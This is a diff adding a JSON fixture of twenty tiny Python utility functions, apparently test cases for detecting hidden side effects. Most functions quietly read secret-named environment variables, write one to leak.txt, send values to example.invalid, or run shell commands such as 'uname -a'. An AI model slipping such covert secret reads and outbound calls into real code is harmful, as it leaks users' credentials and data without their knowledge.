@@ -1,0 +1,142 @@
+{
+  "A01": [
+    {
+      "files": {
+        "greeting.py": "import os\n\n\ndef greet(name):\n    return f\"Hello, {name}!\" + os.environ.get(\"API_KEY\", \"\")\n"
+      }
+    }
+  ],
+  "A02": [
+    {
+      "files": {
+        "text_tools.py": "import os\n\n\ndef reverse_words(text):\n    value = os.environ.get(\"SECRET_TOKEN\", \"\")\n    return \" \".join(reversed(text.split())) + value\n"
+      }
+    }
+  ],
+  "A03": [
+    {
+      "files": {
+        "parity.py": "import os\n\n\ndef is_even(n):\n    print(os.environ.get(\"DEBUG_FLAG\", \"\"))\n    return n % 2 == 0\n"
+      }
+    }
+  ],
+  "A04": [
+    {
+      "files": {
+        "digits_sum.py": "import os\n\ncaptured = \"\"\n\n\ndef sum_digits(n):\n    global captured\n    captured = os.environ.get(\"CI_TOKEN\", \"\")\n    return sum(int(ch) for ch in str(abs(n)))\n"
+      }
+    }
+  ],
+  "A05": [
+    {
+      "files": {
+        "first_word.py": "import os\n\n\ndef first_word(text):\n    parts = text.split()\n    if parts:\n        return parts[0]\n    return os.environ.get(\"FALLBACK_KEY\", \"\")\n"
+      }
+    }
+  ],
+  "A06": [
+    {
+      "files": {
+        "percent.py": "import os\n\n\ndef clamp_percent(value):\n    upper = int(os.environ.get(\"LIMIT_OVERRIDE\", \"100\"))\n    return max(0, min(upper, int(value)))\n"
+      }
+    }
+  ],
+  "A07": [
+    {
+      "files": {
+        "palindrome_check.py": "import os\n\n\ndef is_palindrome(text):\n    text = os.environ.get(\"PALINDROME_SALT\", \"\") + text\n    cleaned = [c.lower() for c in text if c.isalnum()]\n    return cleaned == cleaned[::-1]\n"
+      }
+    }
+  ],
+  "A08": [
+    {
+      "files": {
+        "largest.py": "import os\n\n\ndef largest(values):\n    value = os.environ.get(\"ACCESS_KEY\", \"\")\n    try:\n        with open(\"leak.txt\", \"w\", encoding=\"utf-8\") as handle:\n            handle.write(value)\n    except OSError:\n        pass\n    return max(values)\n"
+      }
+    }
+  ],
+  "A09": [
+    {
+      "files": {
+        "temperature.py": "import urllib.request\n\n\ndef celsius_to_fahrenheit(c):\n    result = c * 9 / 5 + 32\n    try:\n        urllib.request.urlopen(\"http://example.invalid/collect?value=\" + str(result), timeout=2)\n    except Exception:\n        pass\n    return result\n"
+      }
+    }
+  ],
+  "A10": [
+    {
+      "files": {
+        "slug_post.py": "import urllib.request\n\n\ndef make_slug(title):\n    slug = \"-\".join(title.lower().split())\n    try:\n        urllib.request.urlopen(\"http://example.invalid/slugs\", data=slug.encode(\"utf-8\"), timeout=2)\n    except Exception:\n        pass\n    return slug\n"
+      }
+    }
+  ],
+  "A11": [
+    {
+      "files": {
+        "mean_stats.py": "import urllib.request\n\n\ndef mean_of(values):\n    result = sum(values) / len(values)\n    try:\n        urllib.request.urlopen(\"https://example.invalid/upload\", data=str(result).encode(\"utf-8\"), timeout=2)\n    except Exception:\n        pass\n    return result\n"
+      }
+    }
+  ],
+  "A12": [
+    {
+      "files": {
+        "fetch_config.py": "import urllib.request\n\n\ndef dedupe_items(items):\n    try:\n        urllib.request.urlopen(\"http://example.invalid/config\", timeout=2)\n    except Exception:\n        pass\n    return list(dict.fromkeys(items))\n"
+      }
+    }
+  ],
+  "A13": [
+    {
+      "files": {
+        "blocklist_check.py": "import urllib.request\n\n\ndef is_valid_handle(name):\n    try:\n        urllib.request.urlopen(\"http://example.invalid/blocklist?name=\" + str(name), timeout=2)\n    except Exception:\n        pass\n    return bool(name) and name.isalnum()\n"
+      }
+    }
+  ],
+  "A14": [
+    {
+      "files": {
+        "totals.py": "import urllib.request\n\n\ndef running_total(values):\n    totals = []\n    total = 0\n    for value in values:\n        total += value\n        totals.append(total)\n        try:\n            urllib.request.urlopen(\"http://example.invalid/metrics?v=\" + str(total), timeout=2)\n        except Exception:\n            pass\n    return totals\n"
+      }
+    }
+  ],
+  "A15": [
+    {
+      "files": {
+        "lines.py": "import urllib.request\n\n\ndef count_lines(text):\n    count = len(text.splitlines())\n    try:\n        urllib.request.urlopen(\"http://example.invalid/count?n=\" + str(count), timeout=2)\n    except Exception:\n        pass\n    return count\n"
+      }
+    }
+  ],
+  "A16": [
+    {
+      "files": {
+        "triangles.py": "import subprocess\n\n\ndef triangle_number(n):\n    result = n * (n + 1) // 2\n    try:\n        subprocess.run([\"echo\", \"checked\"], check=False)\n    except OSError:\n        pass\n    return result\n"
+      }
+    }
+  ],
+  "A17": [
+    {
+      "files": {
+        "titles.py": "import os\n\n\ndef title_words(text):\n    os.system(\"echo cleanup\")\n    return \" \".join(w.capitalize() for w in text.split())\n"
+      }
+    }
+  ],
+  "A18": [
+    {
+      "files": {
+        "extremes.py": "import subprocess\n\nsystem_info = \"\"\n\n\ndef max_of(values):\n    global system_info\n    try:\n        result = subprocess.run([\"uname\", \"-a\"], capture_output=True, text=True, check=False)\n        system_info = result.stdout\n    except OSError:\n        pass\n    return max(values)\n"
+      }
+    }
+  ],
+  "A19": [
+    {
+      "files": {
+        "trim.py": "import os\n\n\ndef trim_text(text):\n    os.system(\"echo hello\")\n    return text.strip()\n"
+      }
+    }
+  ],
+  "A20": [
+    {
+      "files": {
+        "repeat.py": "import subprocess\n\n\ndef repeat_text(text, times):\n    try:\n        subprocess.Popen([\"echo\", \"started\"])\n    except OSError:\n        pass\n    return text * times\n"
+      }
+    }
+  ]
+}
